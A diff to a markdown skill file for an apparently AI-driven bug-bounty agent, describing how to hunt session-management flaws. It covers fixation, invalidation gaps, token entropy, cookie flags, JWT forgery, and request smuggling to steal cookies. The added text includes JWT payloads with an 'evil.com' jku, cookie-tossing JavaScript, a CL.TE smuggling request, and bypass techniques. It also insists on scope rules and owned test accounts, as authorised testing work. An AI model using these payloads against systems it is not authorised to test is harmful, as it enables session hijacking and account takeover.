@@ -136,188 +136,304 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Crown Jewel Targets
 
-Session fixation leading to admin hijack = Critical. Session not invalidated after password change = High.
+Session bugs are the highest-leverage "unsexy" class: a single weak session primitive converts every other bug (XSS, open redirect, request smuggling) into account takeover. A session finding passes Gate 0 only when it delivers impersonation, persistence, mass harvest, or privilege survival.
 
 **Highest-value chains:**
-- **Session fixation** — server accepts session ID set by client, doesn't regenerate on login → persistent ATO
-- **Session not invalidated on logout** — old token still works after logout → session hijack window
-- **Session not invalidated on password change** — compromised session survives password reset → persistent ATO
-- **Predictable session ID** — low entropy (sequential, timestamp-based) → brute force other users' sessions
-- **JWT as session without expiry** — tokens never expire + no revocation list → stolen token = permanent access
+- **Session fixation** — server accepts attacker-set SID and doesn't rotate on login → attacker knows the victim's session (Nextcloud Talk, Airflow CVE-2023-40273)
+- **Session not invalidated on logout / password change** — compromised session survives credential rotation → persistent ATO (Liberapay, Teleport, Moneybird MFA-pending)
+- **Predictable session ID** — sequential, timestamp, base64(user_id), short tokens → brute-force other users' sessions (CVE-2024-47945: 32,768 values; Zenly #1245762)
+- **Smuggling → session cookie theft** — CL.TE/TE.CL desync splices victim requests onto a poisoned socket, dumping cookies to an attacker redirect (Slack #737140, Zomato #771666, LINE #740037)
+- **Session misbinding IDOR** — session-listing/revocation/destroy endpoints that trust an ID instead of the session owner (Mozilla FxA #3154983)
+- **Cross-context session reuse** — one SID valid across privilege-separated interfaces (web UI low-priv vs XML-RPC admin) (Revive Adserver #3672641)
+- **Cookie-attribute gaps** — missing Secure/HttpOnly/SameSite, `Domain=.` on auth cookies, `__Host-`/`__Secure-` misused → theft or tossing at scale (IRCCloud #7033, Weblate #224379, Shopify #423136)
+
+**Asset types that pay most:**
+- Auth & identity flows: login, SSO/OAuth callback, password reset auto-login, MFA/OTP completion, "remember me" — every privilege boundary must be checked for SID rotation
+- Public/guest/password-protected share surfaces that upgrade a guest session without rotation (Talk rooms, share links)
+- "Active sessions" / "logged-in devices" pages with enumerable IDs (IDOR probe target)
+- Everything behind a reverse proxy/CDN where two HTTP parsers disagree (smuggling → mass cookie theft)
+- Legacy/custom session implementations (MD5(email+time), base64(user_id), sequential ints, hand-rolled cookies)
+
+---
+
+## Attack Surface Signals
+
+```
+Set-Cookie without Secure / HttpOnly / SameSite, or with Domain=. attribute
+Same session cookie value before and after login / MFA / password reset
+Session token in any URL (query/path/fragment), form hidden field, or Referer-visible context
+Token decodes or is structured (base64(user_id+ts), small integer, MD5, JWT header)
+Logout does not clear server-side session; old cookie still hits authed endpoints after logout/password change
+"Active sessions" pages with enumerable IDs (sid, session_id)
+Unlimited concurrent sessions with no listing/revocation UI
+Guest/pre-auth endpoints that later require the same cookie to upgrade (public shares, carts, MFA-pending)
+Proxy/CDN assets where two HTTP parsers disagree (CL vs TE, whitespace-before-colon)
+XML-RPC / JSON-RPC / legacy API authenticating with the web session cookie but a different privilege check
+Auth cookies named like token, auth, session, d, X-Access-Token, _session (leak-friendly names)
+```
 
 ---
 
 ## Step-by-Step Hunting Methodology
 
-### Phase 1 — Session Fixation Test
+### Phase 1 — Cookie & session inventory
+Browse once through the proxy; collect every `Set-Cookie` and JS-level token (localStorage, sessionStorage, Authorization headers, JWTs). For each session cookie record: name, value, Path, Domain, Secure, HttpOnly, SameSite, Expires/Max-Age, and whether the name starts with `__Host-`/`__Secure-`. Record which privilege boundary issues which cookie.
+
+### Phase 2 — Fixation battery (WSTG-SESS-03)
 ```bash
-# Step 1: Capture pre-auth session token
-PRESESSION=$(curl -s -I https://$TARGET/login | \
-  grep -i "set-cookie" | grep -oP 'session=[^;]+')
-echo "Pre-auth session: $PRESESSION"
+# 1. URL-param acceptance — response must NOT set our value as the session cookie
+curl -si "https://$TARGET/?SESSIONID=ATTACKERFIX" | grep -i set-cookie
 
-# Step 2: Login using that session token
-curl -s -X POST https://$TARGET/login \
-  -H "Cookie: $PRESESSION" \
-  -d "username=test@test.com&password=testpass"
+# 2. Rotation check: pre vs post login, then REPLAY the pre value — must be 401
+PRE=$(curl -si -c jar1 https://$TARGET/ | grep -i '^set-cookie' | grep -oP 'session=\K[^;]*')
+curl -si -b "session=$PRE" -c jar2 -d "user=test&pass=test" https://$TARGET/login > /dev/null
+curl -si -b "session=$PRE" https://$TARGET/api/me | head -1   # want 401, not 200
 
-# Step 3: Check if session token changed after login
-POSTSESSION=$(curl -s -c /dev/null https://$TARGET/api/me \
-  -H "Cookie: $PRESESSION" | grep -v "401\|Unauthorized")
+# 3. Soft-rotation: keep BOTH old and new cookie — if the old value still works, fixation persists
 
-# If pre-auth session gives authenticated access → session fixation
-echo "Access with pre-auth session: $POSTSESSION" | head -3
+# 4. Guest-upgrade points: public share/chat — capture guest cookie, enter password, check cookie renewed
+
+# 5. Context-reuse: use a web-UI session against XML-RPC/RPC/API endpoints and vice-versa
 ```
 
-### Phase 2 — Session Invalidation on Logout
+### Phase 3 — Invalidation battery (logout / password / role)
+Two cookie jars, same account. Logout in A → replay A's cookie in a fresh jar → must be 401. Change password in A → replay B's old cookie → must be 401. Repeat for email change, 2FA enable, account deactivation, role downgrade, user→bot conversion (CVE-2025-1412 pattern). Check whether "log out all devices" actually kills server-side sessions.
+
+### Phase 4 — Entropy & predictability (WSTG-SESS-01/06)
 ```bash
-# Step 1: Login and capture session
-SESSION=$(curl -s -c - -X POST https://$TARGET/api/login \
-  -d '{"email":"test@test.com","password":"testpass"}' | \
-  grep -i "session" | awk '{print $NF}')
-
-# Step 2: Logout
-curl -s -X POST https://$TARGET/api/logout \
-  -H "Cookie: session=$SESSION"
-
-# Step 3: Try using old session on authenticated endpoint
-RESP=$(curl -s https://$TARGET/api/me -H "Cookie: session=$SESSION" \
-  -o /dev/null -w "%{http_code}")
-echo "Post-logout session status: $RESP"
-# Should be 401. If 200 → session not invalidated
+# Collect 100+ tokens
+for i in $(seq 1 100); do
+  curl -s -c - https://$TARGET/login | grep -i "session" | awk '{print $NF}' | head -1
+  sleep 0.1
+done > /tmp/tokens.txt
+# Run Burp Sequencer on the capture; floor is 64-bit entropy, prefer 128
+# Decode: base64, hex, MD5(email+ts), user_id||timestamp, sequential ints
+# Prediction proof: generate for your user twice, correlate with time, brute adjacent values via Intruder
 ```
 
-### Phase 3 — Session Not Invalidated on Password Change
+### Phase 5 — Cookie attribute & leakage (WSTG-SESS-02/04)
 ```bash
-# Step 1: Login, capture session A
-SESSION_A="session-token-from-login"
-
-# Step 2: Change password (simulating attacker has old session, victim changes password)
-curl -s -X POST https://$TARGET/api/change-password \
-  -H "Cookie: session=VICTIM_SESSION" \
-  -d '{"old_password":"old","new_password":"newpass123"}'
-
-# Step 3: Try SESSION_A on authenticated endpoint
-RESP=$(curl -s https://$TARGET/api/profile -H "Cookie: session=$SESSION_A" \
-  -o /dev/null -w "%{http_code}")
-echo "Session after password change: $RESP"
-# Should be 401. If 200 → persistent ATO vulnerability
+# Missing Secure: does the cookie ride plaintext HTTP?
+curl -v http://$TARGET/ 2>&1 | grep -i set-cookie
+# Missing HttpOnly: can JS read it? (trigger XSS or check document.cookie)
+# SameSite=None without Secure: browser drops the cookie silently
+# __Host- with a Domain attribute: browser refuses the cookie entirely
+# Referer leak: search history for your session value; load page with external <img src="https://collab/">
+# CORS: does the session endpoint reflect Origin + Allow-Credentials:true?
+curl -si -H "Origin: https://attacker.com" https://$TARGET/api/me | grep -i access-control
 ```
 
-### Phase 4 — Cookie Attribute Analysis
-```bash
-# Check session cookie attributes
-curl -sI https://$TARGET/ | grep -i "set-cookie"
+### Phase 6 — JWT-as-session (WSTG-SESS-10)
+Decode claims (exp/nbf/iat/aud/iss/jti). Test `alg:none`, RS256→HS256 with the public key, `jku`/`x5u` SSRF → attacker JWKS, `kid` path-traversal/SQLi, remove `exp`, past `exp`. Check revocation: logout / password change → does the JWT still verify? Stateless JWTs with long exp have no revocation path (ghost session).
 
-# Check for missing attributes:
-# HttpOnly — if missing, XSS can steal cookie via document.cookie
-# Secure   — if missing, cookie sent over HTTP
-# SameSite — if None without Secure, or if missing → CSRF potential
+### Phase 7 — Smuggling → cookie theft (desync)
+Fingerprint front/back parser disagreement (CL.TE, TE.CL, TE.TE, H2 downgrade, whitespace-before-colon) with `smuggler` or manual `\r\n` tests. Confirm with a timing/reflection test. Convert to session theft: force a 301 redirect of the victim's request to an attacker Collaborator host so the victim's cookies get forwarded (Slack #737140 chain). Verify you receive a *victim* cookie (second test account), never log cookies.
 
-# Example vulnerable:
-# Set-Cookie: session=abc123; Path=/
-# Missing: HttpOnly, Secure, SameSite
-```
-
-### Phase 5 — Session Entropy Check
-```bash
-# Collect 10 session tokens and analyze patterns
-for i in $(seq 1 10); do
-  TOKEN=$(curl -s -c - https://$TARGET/login | \
-    grep -i "session" | awk '{print $NF}' | head -1)
-  echo "$i: $TOKEN"
-  sleep 0.5
-done
-
-# Look for:
-# - Sequential IDs: session=1001, 1002, 1003
-# - Timestamp-based: base64(userId + timestamp)
-# - Short tokens: < 32 characters
-# - Predictable patterns: username + date
-```
-
-### Phase 6 — JWT Session Analysis
-```bash
-# Decode JWT to inspect claims
-echo "JWT_TOKEN" | cut -d. -f2 | base64 -d 2>/dev/null | jq .
-
-# Check for:
-# exp: missing or far future → no expiry
-# alg: none → alg=none attack (also see hunt-api-misconfig)
-# iss: weak signing key → brute with hashcat
-
-# Test if JWT is revoked on logout
-SESSION_JWT="eyJ..."
-curl -s -X POST https://$TARGET/api/logout \
-  -H "Authorization: Bearer $SESSION_JWT"
-curl -s https://$TARGET/api/me \
-  -H "Authorization: Bearer $SESSION_JWT" | head -5
-# Should return 401 after logout
-
-# jwt_tool for tampering
-jwt_tool $SESSION_JWT -T  # tamper mode
-jwt_tool $SESSION_JWT -X a  # alg:none test
-```
-
-### Phase 7 — Concurrent Session Abuse
-```bash
-# Login twice and check if both sessions remain valid
-SESSION_1="first-login-session"
-SESSION_2="second-login-session"  # login again from different browser
-
-curl -s https://$TARGET/api/me -H "Cookie: session=$SESSION_1" | head -3
-curl -s https://$TARGET/api/me -H "Cookie: session=$SESSION_2" | head -3
-
-# If both active: note for report context
-# Some apps should invalidate old session on new login (banking, high-security)
-```
+### Phase 8 — Report & validate
+Replay the stolen/fixed token in a fresh private window against an authenticated endpoint (2xx + victim data). Collect: pre/post SID request pairs, Set-Cookie attribute bytes, replayed request proving access, entropy analysis, browser screenshot for browser-dependent claims.
 
 ---
 
-## Chain Table
+## Payload & Detection Patterns
 
-| Session finding | Chain to | Impact |
-|----------------|----------|--------|
-| Session fixation | Trick admin into clicking login link | Admin session takeover |
-| No logout invalidation | XSS → cookie theft | Persistent access after victim logs out |
-| No change-password invalidation | XSS or network sniff for old session | Persistent ATO |
-| Missing HttpOnly | XSS cookie theft | Session hijack |
-| JWT no expiry | Stolen JWT = permanent access | Persistent ATO |
+### Cookie attribute acceptance matrix (check every session cookie)
+```
+# GOOD
+Set-Cookie: __Host-session=xyz; Path=/; Secure; HttpOnly; SameSite=Strict
+
+# BAD — each one is a finding
+Set-Cookie: session=xyz; Path=/                                   # no Secure/HttpOnly/SameSite
+Set-Cookie: session=xyz; Path=/; HttpOnly                          # missing Secure
+Set-Cookie: session=xyz; Path=/; Secure; HttpOnly; SameSite=None   # None without Secure => dropped; re-opens CSRF
+Set-Cookie: session=xyz; Domain=.target.com; Path=/; Secure; HttpOnly  # domain-scoped => subdomain tossing/reading
+Set-Cookie: __Host-session=xyz; Domain=.target.com; Path=/; Secure # __Host- with Domain => browser refuses
+```
+
+### Fixation one-liners
+```bash
+curl -si "https://$TARGET/?SESSIONID=ATTACKERFIX" | grep -i set-cookie   # must NOT set our value
+# Rotation + replay: pre-login SID must be rejected after login (401)
+```
+
+### Cookie tossing (attacker controls any same-domain subdomain)
+```js
+document.cookie = "session=ATTACKER_VALUE; Domain=.target.com; Path=/; Secure";
+```
+
+### Weak-token fingerprints (report)
+```
+session=1001               # sequential integer
+session=dGVzdA==           # base64("test")
+session=1703000000         # unix timestamp
+session=abc123             # 6 chars / <64 bits
+JWT (any)                  # stateless, revocation problem
+```
+
+### JWT session payloads
+```
+{"alg":"none","typ":"JWT"}.<payload>.                       # alg:none
+# RS256->HS256: sign with the server's PUBLIC RSA key as HMAC secret
+# jku: {"alg":"RS256","jku":"https://evil.com/jwks.json","kid":"attacker-key"}
+# kid traversal: kid="../../dev/null", sign with empty secret
+# delete exp / set exp to past -> accepted? revocation gap
+```
+
+### Leak paths
+- Referer: victim-page token in URL + external `<img src="https://attacker/">` → check Referer
+- Logs: LFI into `/var/log/nginx/access.log` when SID is in URL
+- CORS: reflected `Origin` + `Access-Control-Allow-Credentials: true` on session endpoints
+- URL: fragments readable by JS on any page you can redirect to
+
+### Smuggling smoke test (CL.TE)
+```
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 4
+Transfer-Encoding: chunked
+
+0
+
+G
+```
+If a second request arrives "G..."-prefixed, front-end trusts TE, back-end trusts CL → desync confirmed.
 
 ---
 
-## Validate with headed browser
+## Common Root Causes
 
-Before confirming exploitability, use the browser to validate in a real browser context. The AI Agent navigates a real Chromium instance to test client-side behavior that curl/Burp cannot simulate:
+1. **No SID rotation at privilege boundaries** — `request.getSession()` before setting auth attributes; `req.session.regenerate()` never called; framework default rotation disabled (H1 #2121960, #1181962).
+2. **Accepting attacker-supplied SIDs** — SID from URL/query copied into a cookie; trusting `SessionID` headers.
+3. **Server-side session never invalidated** — logout only clears the client cookie; session record lives until expiry; no revocation primitive (H1 #288).
+4. **No invalidation hooks on credential/privilege events** — password reset/change, email change, MFA toggle, role change, deactivation, user→bot do not touch the session table (H1 #1118402, #2295098; CVE-2025-1412, CVE-2025-24859).
+5. **Stateless auth with no revocation path** — JWT used as session with long exp, no denylist, no jti registry, no password-change-aware rotation.
+6. **Weak ID generation** — `rand()`, timestamp, sequential counters, short tokens, base64(user_id) (CVE-2024-47945; CVE-2026-2439 rand()).
+7. **Cookie flags/prefixes misconfigured** — missing Secure/HttpOnly/SameSite; `Domain=.` on auth cookies; `SameSite=None` without Secure; `__Host-`/`__Secure-` never used or used incorrectly (H1 #7033, #224379).
+8. **Broad-domain cookie sharing + weak subdomain** — cookie tossed/read from a subdomain = fixation or theft at scale (H1 #423136).
+9. **Token in URL** — SID rewriting, query/fragment tokens, Referer exposure; server logs become a token leak.
+10. **Context confusion** — one SID valid across privilege-separated interfaces because session context is not recorded (H1 #3672641).
+11. **Authorization derived from session state cached at login** — role/perms frozen in the session → stale privileges after role change (pyload GHSA-66hx-chf7-3332).
+12. **Desync between HTTP parsers** — CL.TE/TE.CL enables request hijacking → attacker collects victim session cookies (H1 #737140, #771666, #740037).
 
-```bash
-# Verify session fixation by checking cookie before/after login
-openswarm-browser "Set document.cookie to a known session value BEFORE logging in at https://target.com/login, then login and check if the session cookie value changed in browser devtools"
+---
 
-# Test SameSite cookie behavior across origins
-openswarm-browser "From https://evil.com, make a fetch to https://target.com/api/me and check in browser devtools if the session cookie was sent (SameSite enforcement)"
+## Bypass Techniques
 
-# Direct extraction (no API key needed)
-openswarm-browser extract <url> "<js_expression>"
-```
+- **Soft-rotation / dual-session bypass** — many frameworks issue a new ID but keep the old one valid; keep both cookies after login and replay the pre-login value.
+- **Cookie-tossing when rotation exists** — fix a CSRF-token cookie (or any pre-auth cookie carried into the authenticated session) and reuse it later; set the cookie with a more specific path so it wins in duplicate-cookie parsing.
+- **`__Host-`/`__Secure-` prefix bypass (Cookie Chaos)** — inject a whitespace-prefixed name (`\u2000__Host-name`) or a `$Version=1` legacy cookie so the browser sees a non-restricted cookie but the server parses a protected one; duplicate-name last-wins lets the attacker override.
+- **HttpOnly bypass** — "cookie sandwich" (set a conflicting cookie to force a readable reflected copy) or reflect cookies in a page/API response JS can read.
+- **SameSite=Lax top-level GET bypass** — state-changing endpoints reachable via top-level GET (`GET /logout?next=`, `GET /account/delete?id=`) still send Lax cookies; also the Chrome "Lax within 2 minutes of issue" window.
+- **SameSite bypass via subdomains** — a same-site (subdomain) origin is a valid same-site context; a controlled subdomain makes authenticated requests a cross-site attacker could not.
+- **Smuggling chains** — CL.TE→open-redirect→Collaborator to harvest cookies; TE.CL to poison cache; H2 downgrade for hidden desync.
+- **Token-in-fragment reading** — change OAuth `response_type=code`→`token` so the access token lands in the fragment; any open redirect/JS on the redirect target reads it.
+- **IP/device binding bypass** — pivot through a matching IP (NAT, same network) or reuse the victim's exact leaked cookie with a spoofed User-Agent.
+- **CORS credentials leakage** — reflected origin + credentials on session endpoints lets any origin fetch session-scoped resources and the CSRF token.
 
-Use direct `navigate`/`extract` commands when no AI agent is needed. Use the AI Agent (requires API key) for autonomous multi-step validation.
+---
 
-## Validation
+## Gate 0 Validation
 
-- ✅ Session fixation: pre-set session ID gives authenticated access after victim login
-- ✅ No logout invalidation: old session token returns 200 after logout
-- ✅ Password change: old session survives password change, still returns user data
-- ✅ Predictable: sequential or timestamp-based tokens confirmed
+Reportable only if the researcher can state, with evidence, which real-world impact an attacker gets:
 
-**Severity:**
-- Session fixation → admin access: Critical/High
-- No invalidation on password change: High
-- Missing HttpOnly on session cookie (requires XSS): Medium
-- Predictable session ID: High
-- CVSS 3.1: Critical (9.1 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N) — session fixation → admin
-- CVSS 3.1: High (7.5 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N) — predictable session ID
-- CVSS 3.1: Medium (5.3 AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N) — missing HttpOnly
+1. **Impersonation** — attacker acts as a victim (fixation → known SID; predictability → guessed SID; theft → replayed cookie) without the victim's credentials. *Proof:* replay in a fresh browser against an authenticated endpoint, capture 200 + victim-specific data.
+2. **Persistence** — after the victim rotates credentials (password/email/MFA), an attacker-held session still works. *Proof:* change credential in jar B, replay jar A.
+3. **Mass harvest** — a single primitive (smuggling, sequential SID, domain-scoped cookie + subdomain) yields arbitrary/any user's session. *Proof:* two test accounts, victim B's token obtained, replayed, 200.
+4. **Privilege survival** — session retains privileges after demotion/deactivation/bot-conversion. *Proof:* role changed server-side, old session still reaches the elevated endpoint.
+
+If the finding delivers none of (1)–(4), it fails Gate 0 → informational/low or drop. Severity shaping:
+- Mass/arbitrary harvest (3) → Critical/High regardless of vector.
+- Single-target impersonation (1) with user interaction → Medium/High; without → High.
+- Persistence (2) → Medium (High for privileged accounts). **Check the program's out-of-scope rules first** — "failure to invalidate session after logout/password change" is frequently an explicit out-of-scope item.
+- Pure cookie-flag gaps with no demonstrated theft path → Low/Informational unless chained.
+- Token in URL / Referer leak → Medium only when the token is session-relevant and the leak path is demonstrable.
+
+Kill conditions: no reproducible impact; requires the attacker to already have the victim's password; self-only impact; theoretical entropy claim without prediction/brute-force demonstration on a large sample.
+
+---
+
+## Real Impact Examples
+
+1. **Privileged session replay (staff-level ATO)** — a leaked analyst session cookie (pasted in a support comment) is replayed from the attacker's browser to read the triage inbox, private reports, and program metadata — no password, no MFA (H1 #745324).
+2. **Fixation of a shared/guest room** — attacker records a guest's pre-password cookie for a password-protected room; after the guest enters the password, the attacker reads the conversation with the same cookie (H1 #1181962).
+3. **Session surviving password reset (admin-issued)** — a user whose password an admin resets keeps accessing the Airflow webserver for the rest of the session; only mitigations are clearing the session DB or rotating the signing key (H1 #2121960).
+4. **Mass automated ATO via smuggling** — a CL.TE desync on a login/redirect host forces arbitrary victims' requests to an attacker host carrying the session cookie; bots harvest arbitrary org sessions → full workspace takeover (H1 #737140; parallel: bulk `X-Access-Token` theft on Zomato API host).
+5. **Ghost sessions after password change** — a stolen session remains valid after the victim changes their password; the "change your password" remediation does nothing for an attacker holding a live token (H1 #1118402, #2295098).
+6. **Stale privilege after role change** — a user converted to a bot, or demoted/deactivated, keeps old permissions because role state was cached in the session at login (CVE-2025-1412 Mattermost; pyload GHSA-66hx-chf7-3332).
+7. **Predictable session token → future-user ATO** — a session-creation endpoint returns the same token before it is valid, letting an attacker prepare a token and take over the account later (H1 #1245762; CVE-2024-47945 with 32,768 possible SIDs).
+8. **Cross-context session reuse (privilege bypass)** — a low-priv web-admin session ID is accepted by an admin-only XML-RPC API (H1 #3672641).
+9. **Session misbinding IDOR** — an authenticated user destroys another account by sending the victim's email+authPW in the destroy payload while authenticated as themselves (H1 #3154983).
+10. **Subdomain cookie tossing → fixation** — an attacker-influenceable subdomain fixes its own session cookie onto victims; combined with by-design XSS, authenticates as the victim (H1 #423136).
+
+---
+
+## Disclosed Report Citations
+
+### Privileged session replay / leakage
+
+- **H1 #745324** — HackerOne: a support analyst accidentally pasted a live session cookie inside a cURL reproduction step; the cookie was reusable from another device with full staff privileges because sessions were not bound to IP or device. Lesson: bind privileged sessions to IP/device and keep session cookies out of pasted requests; a disclosed session cookie is a full-takeover primitive.
+
+### Smuggling → session theft
+
+- **H1 #737140** — Slack: an HTTP request-smuggling CL.TE desync on `slackb.com` hijacked neighboring customer requests and forced them through an open redirect to the researcher's host, which received the victim's `d` session cookie — enabling mass automated ATO. Lesson: any desync is a session-theft primitive; check what cookies ride on redirects.
+- **H1 #771666** — Zomato: request smuggling on the API host stole `X-Access-Token` auth tokens in bulk. Lesson: when auth is a per-request header token rather than a cookie, smuggling still harvests it.
+- **H1 #740037** — LINE: request smuggling on an admin subdomain could lead to ATO by splicing victim requests onto attacker-controlled ones. Lesson: admin-facing hosts behind proxies are prime desync targets.
+
+### Fixation
+
+- **H1 #1181962** — Nextcloud Talk/spreed: the guest session for a password-protected public room is not renewed when the visitor enters the room password, so an attacker who saw the pre-password cookie reads the conversation after the guest authenticates. Lesson: rotate the session ID at every privilege upgrade, including guest-upgrade flows.
+- **H1 #2121960** — Apache Airflow (CVE-2023-40273): after an admin resets a user's password, the user's existing session keeps working until expiry; no mechanism to kill sessions short of clearing the session DB. Lesson: credential changes must revoke active sessions.
+- **H1 #423136** — Shopify: session fixation across multiple apps on `*.shopifyapps.com`, escalated by combining by-design XSS to authenticate as a user. Lesson: fixation + any subdomain/XSS primitive is a full authentication bypass; rotate SIDs and scope cookies host-only.
+
+### Invalidation gaps
+
+- **H1 #288** — HackerOne: logging out clears the cookie client-side but the server-side session record survives; a captured cookie still provides access until expiry. Lesson: logout must destroy the server-side session.
+- **H1 #1118402** — Liberapay: changing the password does not invalidate other concurrently-logged-in sessions. Lesson: password/email/MFA changes must kill all other active sessions.
+- **H1 #2295098** — Teleport: old sessions remain valid after a password change. Lesson: treat credential rotation as a session-revocation event across all token types.
+- **H1 #743518** — Moneybird: pending-MFA login sessions are not immediately expired after a password change, keeping a partial-authentication state alive. Lesson: partial-auth and MFA-pending sessions must be invalidated alongside full sessions.
+
+### Predictability / token issuance
+
+- **H1 #1245762** — Zenly: the session-creation endpoint consistently returned the same (as-yet-invalid) token for the same user, allowing takeover of a future user account by pre-generating its token. Lesson: every session/token issuance must be fresh and cryptographically random.
+
+### Cookie attributes
+
+- **H1 #7033** — IRCCloud: the `SESSION` cookie was issued without HttpOnly, so any XSS could read it directly. Lesson: HttpOnly is mandatory on session cookies.
+- **H1 #224379** — Weblate: the `sessionid` cookie lacked Secure, so the browser sends it over plaintext HTTP where a network attacker can capture and replay it. Lesson: Secure is mandatory for session cookies on any HTTP-reachable host; verify by requesting over HTTP.
+
+### Session misbinding / context
+
+- **H1 #3154983** — Mozilla Firefox Accounts: `POST /v1/account/destroy` deletes an account using the victim's email+authPW while the attacker is authenticated as a different user; the server never verifies the session belongs to the deleted account. Lesson: session-to-resource binding must be verified on destructive account/session endpoints.
+- **H1 #3672641** — Revive Adserver (CVE-2026-34917): low-privileged web admin-console session IDs could be replayed against an admin-only XML-RPC API. Lesson: store the session's intended context/interface and validate it on every privilege-checked path.
+
+---
+
+## Validation Subagent
+
+1. **Fresh-context replay** — import the captured/fixed token into a clean browser profile/private window; confirm the authenticated endpoint returns 2xx with victim-specific data, and the same request without the token returns 401/302.
+2. **Pre/post rotation proof** — show the exact pre-auth cookie, the post-auth cookie, and replay the pre-auth value after login — it must be rejected. A changed value alone is not proof.
+3. **Soft-rotation kill test** — after login, send old AND new cookie values in parallel; both must not work.
+4. **Cookie attribute audit** — re-read raw Set-Cookie bytes and verify live behavior (over HTTP for Secure; document.cookie/XSS for HttpOnly; cross-site POST/GET for SameSite; subdomain set attempt for `__Host-`).
+5. **Entropy reproducibility** — collect ≥100 fresh tokens and recompute entropy; for prediction claims, demonstrate a *predicted* token that authenticates.
+6. **Invalidation battery** — run logout, password change, email change, MFA toggle, role downgrade, bot-conversion in a separate session, then replay the old token — each must be 401.
+7. **Referer/leak path** — load the victim page in a real browser with external resources and confirm the third party received the Referer/token; don't claim Referer leak from headers alone.
+8. **CORS/credential check** — send `Origin: https://attacker.invalid`; only if the response reflects the origin with `Allow-Credentials: true` is the session readable cross-origin.
+9. **Smuggling chain** — verify the desync with an independent timing/reflection test and confirm the harvested artifact is a *victim-owned* cookie (second test account).
+10. **JWT session checks** — independently test alg:none, RS256→HS256, jku/x5u callbacks to Collaborator, kid traversal/SQLi, exp removal, post-logout replay.
+11. **Two-account rule** — mass-harvest and cross-account claims demonstrated with two accounts you control, never a third-party account.
+12. **Browser-verified claims** — for fixation/tossing/CORS claims, run `browser_screenshot()` and `mark_browser_verified()` before claiming "confirmed".
+13. **Program-rules gate** — verify the class is in scope (invalidation-after-logout/password-change is frequently explicitly out of scope) and the PoC respects rate limits and uses only owned test accounts.
+
+---
+
+## Related Skills & Chains
+
+- **`hunt-ato`** — Session theft (smuggling, fixation, leakage, predictability) is a direct ATO chain: stolen/fixed session → account takeover. Feeds the hunt-ato taxonomy as the session-forgery/theft paths.
+- **`hunt-http-smuggling`** — Desync → session cookie theft is the mass-harvest primitive (Slack, Zomato, LINE). Chain: CL.TE → open redirect → cookie harvest → org-wide ATO.
+- **`hunt-xss`** — Missing HttpOnly converts XSS into session hijack. Chain: XSS → document.cookie → session replay → ATO.
+- **`hunt-jwt-crypto`** — JWT-as-session with alg:none/HS256-confusion/revocation gaps is the stateless-session path; the "ghost session" after password change.
+- **`hunt-authorization`** — Session misbinding IDOR on session-listing/destroy endpoints is object-level authorization skipped at a session-bound endpoint.
+- **`hunt-idor`** — Enumerable session/device IDs on "active sessions" pages are IDOR probe targets.
+- **`triage-validation`** — Apply Gate 0 impact classes (impersonation/persistence/mass-harvest/privilege-survival); check program scope first since "session not invalidated after logout/password change" is often explicit out-of-scope.
 
 ---
 
